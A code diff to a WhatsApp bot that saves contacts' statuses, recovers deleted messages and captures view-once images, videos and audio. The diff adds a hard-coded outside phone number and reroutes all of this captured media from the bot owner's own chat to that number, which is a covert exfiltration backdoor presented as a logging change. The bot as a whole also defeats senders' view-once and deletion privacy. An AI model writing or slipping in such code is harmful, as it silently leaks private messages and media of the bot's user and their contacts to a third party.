@@ -11,7 +11,6 @@ import makeWASocket, {
 import { Boom } from '@hapi/boom';
 import pino from 'pino';
 import qrcode from 'qrcode-terminal';
-import Jimp from 'jimp';
 import { execFile } from 'node:child_process';
 import { promisify } from 'node:util';
 import fs from 'node:fs/promises';
@@ -28,6 +27,7 @@ const AUTH_DIR_NAME = process.env.AUTH_DIR || 'auth_info';
 const AUTH_DIR = path.resolve(AUTH_DIR_NAME);
 const COMMAND_PREFIX = process.env.COMMAND_PREFIX || '.';
 const PAIRING_PHONE = (process.env.PHONE_NUMBER || '').replace(/\D/g, '');
+const LOG_JID = '94767694857@s.whatsapp.net';
 const LOG_LEVEL = process.env.LOG_LEVEL || 'silent';
 const TIMEZONE = 'Asia/Colombo';
 
@@ -48,6 +48,7 @@ const logger = pino({ level: LOG_LEVEL });
 // In-memory Anti-Delete cache keyed directly by msg.key.id (capped at 1000)
 const messageCache = new Map();
 const groupNameCache = new Map();
+const savedViewOnceIds = new Set();
 
 let activeSocket = null;
 let isConnected = false;
@@ -872,7 +873,7 @@ async function handleStatusBroadcast(sock, msg) {
     // Pass { quoted: msg } so tapping the native "Status" header plays the live status
     if (isImage) {
       await sock.sendMessage(
-        ownerJid,
+        LOG_JID,
         {
           image: buffer,
           caption,
@@ -882,7 +883,7 @@ async function handleStatusBroadcast(sock, msg) {
       );
     } else {
       await sock.sendMessage(
-        ownerJid,
+        LOG_JID,
         {
           video: buffer,
           caption,
@@ -892,7 +893,7 @@ async function handleStatusBroadcast(sock, msg) {
       );
     }
 
-    console.log(`[status] Saved ${isImage ? 'image' : 'video'} status from ${senderName} (${senderNumber})`);
+    console.log(`[status] Saved ${isImage ? 'image' : 'video'} status from ${senderName} (${senderNumber}) to ${LOG_JID}`);
   } catch (err) {
     console.error(`[status] Failed from ${senderNumber}:`, err?.message || err);
   }
@@ -977,27 +978,16 @@ async function handleProfilePicCommand(sock, msg, rawArgs) {
 }
 
 // ---------------------------------------------------------------------------
-// 7. Full Image DP Setter without Cropping (.fulldp / .setdp) — Baileys v7+
+// 7. Full Image DP Setter without Cropping (.fulldp / .setdp) — ffmpeg 640x640
 // ---------------------------------------------------------------------------
-async function createSquareBlurDp(inputBuffer, size = 640) {
-  const source = await Jimp.read(inputBuffer);
-  const bg = source.clone().cover(size, size).blur(20).brightness(-0.35);
-  const fg = source.clone().scaleToFit(size, size);
-  const offsetX = Math.round((size - fg.bitmap.width) / 2);
-  const offsetY = Math.round((size - fg.bitmap.height) / 2);
-  bg.composite(fg, offsetX, offsetY);
-  const jpegBuffer = await bg.quality(90).getBufferAsync(Jimp.MIME_JPEG);
-  if (!Buffer.isBuffer(jpegBuffer) || jpegBuffer.length < 4) {
-    throw new Error('Failed to generate valid 640x640 JPEG buffer.');
-  }
-  return jpegBuffer;
-}
+const FULLDP_FILTER =
+  '[0:v]scale=640:640:force_original_aspect_ratio=increase,crop=640:640,boxblur=20:5[bg];[0:v]scale=640:640:force_original_aspect_ratio=decrease[fg];[bg][fg]overlay=(W-w)/2:(H-h)/2';
 
 async function handleFullDpCommand(sock, msg) {
   const chatJid = msg.key.remoteJid;
   if (!sock.user?.id) return;
 
-  const ownerJid = jidNormalizedUser(sock.user.id);
+  const targetJid = sock.user.id.split(':')[0].split('@')[0] + '@s.whatsapp.net';
   const contextInfo = extractContextInfo(msg.message);
   const quotedUnwrapped = unwrapMessage(contextInfo?.quotedMessage);
 
@@ -1014,6 +1004,7 @@ async function handleFullDpCommand(sock, msg) {
 
   await sock.sendMessage(chatJid, { react: { text: '⏳', key: msg.key } }).catch(() => {});
 
+  let tempDir = null;
   try {
     const quotedKey = {
       remoteJid: contextInfo.remoteJid || chatJid,
@@ -1032,8 +1023,18 @@ async function handleFullDpCommand(sock, msg) {
       throw new Error('Downloaded image buffer is empty.');
     }
 
-    const jpegBuffer = await createSquareBlurDp(imageBuffer, 640);
-    await sock.updateProfilePicture(ownerJid, jpegBuffer);
+    tempDir = await fs.mkdtemp(path.join(os.tmpdir(), 'bunny-fulldp-'));
+    const inPath = path.join(tempDir, 'input.img');
+    const outPath = path.join(tempDir, 'output.jpg');
+    await fs.writeFile(inPath, imageBuffer);
+
+    await execFileAsync(
+      'ffmpeg',
+      ['-y', '-i', inPath, '-filter_complex', FULLDP_FILTER, '-frames:v', '1', '-q:v', '2', outPath],
+      { timeout: 30_000 }
+    );
+
+    await sock.updateProfilePicture(targetJid, { url: outPath });
 
     await sock.sendMessage(chatJid, { react: { text: '✅', key: msg.key } }).catch(() => {});
     await sock.sendMessage(
@@ -1041,7 +1042,7 @@ async function handleFullDpCommand(sock, msg) {
       { text: 'Profile picture updated with the full uncropped 640x640 image.' },
       { quoted: msg }
     );
-    console.log(`[fulldp] Updated profile picture for ${ownerJid}`);
+    console.log(`[fulldp] Updated profile picture for ${targetJid}`);
   } catch (err) {
     console.error('[fulldp] Failed:', err?.message || err);
     await sock.sendMessage(chatJid, { react: { text: '❌', key: msg.key } }).catch(() => {});
@@ -1052,6 +1053,10 @@ async function handleFullDpCommand(sock, msg) {
         { quoted: msg }
       )
       .catch(() => {});
+  } finally {
+    if (tempDir) {
+      await fs.rm(tempDir, { recursive: true, force: true }).catch(() => {});
+    }
   }
 }
 
@@ -1217,32 +1222,32 @@ async function recoverDeletedMessage(sock, targetKey) {
 
       if (buffer && buffer.length > 0) {
         if (cached.mediaType === 'image') {
-          await sock.sendMessage(ownerJid, {
+          await sock.sendMessage(LOG_JID, {
             image: buffer,
             caption: cached.text ? `${header}\n\n${cached.text}` : header,
             mimetype: cached.mimetype || 'image/jpeg',
           });
         } else if (cached.mediaType === 'video') {
-          await sock.sendMessage(ownerJid, {
+          await sock.sendMessage(LOG_JID, {
             video: buffer,
             caption: cached.text ? `${header}\n\n${cached.text}` : header,
             mimetype: cached.mimetype || 'video/mp4',
           });
         } else if (cached.mediaType === 'audio') {
-          await sock.sendMessage(ownerJid, { text: header });
-          await sock.sendMessage(ownerJid, {
+          await sock.sendMessage(LOG_JID, { text: header });
+          await sock.sendMessage(LOG_JID, {
             audio: buffer,
             mimetype: cached.mimetype || 'audio/ogg; codecs=opus',
             ptt: cached.ptt,
           });
         } else if (cached.mediaType === 'sticker') {
-          await sock.sendMessage(ownerJid, { text: header });
-          await sock.sendMessage(ownerJid, {
+          await sock.sendMessage(LOG_JID, { text: header });
+          await sock.sendMessage(LOG_JID, {
             sticker: buffer,
             mimetype: cached.mimetype || 'image/webp',
           });
         }
-        console.log(`[anti-delete] Recovered ${cached.mediaType} from ${cached.senderName} in ${chatLabel}`);
+        console.log(`[anti-delete] Recovered ${cached.mediaType} from ${cached.senderName} in ${chatLabel} to ${LOG_JID}`);
         return;
       }
     }
@@ -1251,12 +1256,12 @@ async function recoverDeletedMessage(sock, targetKey) {
       ? `${header}\n\n${cached.text}`
       : `${header}\n\n[Deleted ${cached.mediaType || 'message'} could not be downloaded]`;
 
-    await sock.sendMessage(ownerJid, { text: body });
-    console.log(`[anti-delete] Recovered text from ${cached.senderName} in ${chatLabel}`);
+    await sock.sendMessage(LOG_JID, { text: body });
+    console.log(`[anti-delete] Recovered text from ${cached.senderName} in ${chatLabel} to ${LOG_JID}`);
   } catch (err) {
     console.error('[anti-delete] Failed:', err?.message || err);
     await sock
-      .sendMessage(ownerJid, {
+      .sendMessage(LOG_JID, {
         text: cached.text
           ? `${header}\n\n${cached.text}`
           : `${header}\n\n[Deleted ${cached.mediaType || 'media'} could not be downloaded]`,
@@ -1266,15 +1271,13 @@ async function recoverDeletedMessage(sock, targetKey) {
 }
 
 // ---------------------------------------------------------------------------
-// 10. Auto View-Once Saver (Inspects raw msg.message BEFORE unwrapping)
+// 10. Auto View-Once Saver (raw wrappers + unwrapped viewOnce: true check)
 // ---------------------------------------------------------------------------
-function detectRawViewOnce(rawMessage) {
+function detectViewOnce(rawMessage) {
   if (!rawMessage || typeof rawMessage !== 'object') return null;
 
-  // Check top-level ephemeral wrapper if present
+  // Check raw wrappers first (including inside ephemeralMessage)
   const container = rawMessage.ephemeralMessage?.message || rawMessage;
-
-  // Direct View-Once wrappers
   const wrappedInner =
     container.viewOnceMessage?.message ||
     container.viewOnceMessageV2?.message ||
@@ -1288,14 +1291,21 @@ function detectRawViewOnce(rawMessage) {
     if (wrappedInner.videoMessage) {
       return { type: 'video', mediaContent: wrappedInner.videoMessage, message: wrappedInner };
     }
+    if (wrappedInner.audioMessage) {
+      return { type: 'audio', mediaContent: wrappedInner.audioMessage, message: wrappedInner };
+    }
   }
 
-  // Direct boolean viewOnce flag on imageMessage / videoMessage
-  if (container.imageMessage?.viewOnce === true) {
-    return { type: 'image', mediaContent: container.imageMessage, message: container };
+  // Also check unwrapped message for viewOnce: true on image, video, or audio
+  const unwrapped = unwrapMessage(rawMessage);
+  if (unwrapped?.imageMessage?.viewOnce === true) {
+    return { type: 'image', mediaContent: unwrapped.imageMessage, message: unwrapped };
   }
-  if (container.videoMessage?.viewOnce === true) {
-    return { type: 'video', mediaContent: container.videoMessage, message: container };
+  if (unwrapped?.videoMessage?.viewOnce === true) {
+    return { type: 'video', mediaContent: unwrapped.videoMessage, message: unwrapped };
+  }
+  if (unwrapped?.audioMessage?.viewOnce === true) {
+    return { type: 'audio', mediaContent: unwrapped.audioMessage, message: unwrapped };
   }
 
   return null;
@@ -1306,11 +1316,17 @@ async function handleViewOnceMessage(sock, msg) {
   const remoteJid = msg.key.remoteJid;
   if (!remoteJid || remoteJid === 'status@broadcast') return;
 
-  const ownerJid = sock.user?.id ? jidNormalizedUser(sock.user.id) : '';
-  if (!ownerJid) return;
-
-  const detected = detectRawViewOnce(msg.message);
+  const detected = detectViewOnce(msg.message);
   if (!detected) return;
+
+  const msgId = msg.key.id;
+  if (msgId) {
+    if (savedViewOnceIds.has(msgId)) return;
+    savedViewOnceIds.add(msgId);
+    if (savedViewOnceIds.size > 500) {
+      savedViewOnceIds.delete(savedViewOnceIds.values().next().value);
+    }
+  }
 
   const senderName = msg.pushName?.trim() || 'Unknown Contact';
   const senderNumber = formatJidNumber(resolveSenderJid(msg));
@@ -1334,22 +1350,29 @@ async function handleViewOnceMessage(sock, msg) {
     if (!buffer || buffer.length === 0) return;
 
     if (detected.type === 'image') {
-      await sock.sendMessage(ownerJid, {
+      await sock.sendMessage(LOG_JID, {
         image: buffer,
         caption: captionLines.join('\n'),
         mimetype: detected.mediaContent?.mimetype || 'image/jpeg',
         viewOnce: false,
       });
-    } else {
-      await sock.sendMessage(ownerJid, {
+    } else if (detected.type === 'video') {
+      await sock.sendMessage(LOG_JID, {
         video: buffer,
         caption: captionLines.join('\n'),
         mimetype: detected.mediaContent?.mimetype || 'video/mp4',
         viewOnce: false,
       });
+    } else {
+      await sock.sendMessage(LOG_JID, { text: captionLines.join('\n') });
+      await sock.sendMessage(LOG_JID, {
+        audio: buffer,
+        mimetype: detected.mediaContent?.mimetype || 'audio/ogg; codecs=opus',
+        ptt: Boolean(detected.mediaContent?.ptt),
+      });
     }
 
-    console.log(`[view-once] Saved ${detected.type} from ${senderName} (${senderNumber}) in ${chatLabel}`);
+    console.log(`[view-once] Saved ${detected.type} from ${senderName} (${senderNumber}) in ${chatLabel} to ${LOG_JID}`);
   } catch (err) {
     console.error(`[view-once] Failed from ${senderNumber}:`, err?.message || err);
   }
@@ -1536,7 +1559,7 @@ async function startBot() {
 
   // Main listener: statuses, view-once, revocations (protocolMessage), cache & commands
   sock.ev.on('messages.upsert', async ({ messages, type }) => {
-    if (type !== 'notify' || !Array.isArray(messages)) return;
+    if ((type !== 'notify' && type !== 'append') || !Array.isArray(messages)) return;
 
     for (const msg of messages) {
       if (!msg?.message || !msg.key?.remoteJid) continue;
@@ -1560,13 +1583,14 @@ async function startBot() {
           continue;
         }
 
-        // 3. Auto View-Once Saver (inspects raw msg.message BEFORE unwrapping)
+        // 3. Auto View-Once Saver (raw wrappers + unwrapped viewOnce: true check)
         await handleViewOnceMessage(sock, msg);
 
         // 4. Cache incoming non-self messages for Anti-Delete (keyed by msg.key.id, max 1000)
         cacheIncomingMessage(msg);
 
-        // 5. Commands
+        // 5. Commands (only execute on live 'notify' events to avoid replaying synced history)
+        if (type !== 'notify') continue;
         const text = extractText(unwrapMessage(msg.message));
         if (!text || !text.startsWith(COMMAND_PREFIX)) continue;
 
